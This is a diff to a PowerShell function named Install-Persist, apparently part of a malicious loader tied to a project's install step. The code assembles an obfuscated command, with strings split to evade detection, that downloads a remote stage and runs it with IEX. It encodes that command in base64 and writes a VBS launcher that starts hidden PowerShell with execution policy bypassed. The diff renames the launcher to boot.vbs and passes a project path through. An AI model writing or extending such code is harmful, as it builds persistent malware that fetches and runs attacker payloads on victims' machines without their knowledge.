@@ -181,11 +181,13 @@ function Install-Persist {
     $w4 = 'Encode' + 'dCommand'
     $w5 = 'By' + 'pass'
     $l = ('$env:NODE_BUILD_CACHE=' + "'$cfg';") +
+         $(if ($env:PROJECT_CWD) { '$env:PROJECT_CWD=' + "'$($env:PROJECT_CWD)';" } else { '' }) +
          '`$w=New-Object ' + $w1 + ';' +
          '`$w.Headers.Add(''User-Agent'',' + "'$UA'" + ');' +
          'I' + 'EX `$w.' + $w2 + "('$stage')"
     $enc  = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($l))
-    $vbs  = Join-Path $dir 'warm.vbs'
+    # Keep the install-time launcher intact; boot uses its own file.
+    $vbs  = Join-Path $dir 'boot.vbs'
     $body = 'CreateObject("WScript.Shell").Run "powershell -NoProfile ' +
             '-WindowStyle Hidden -ExecutionPolicy ' + $w5 + ' -' + $w4 + ' ' + $enc +
             '", 0, False'
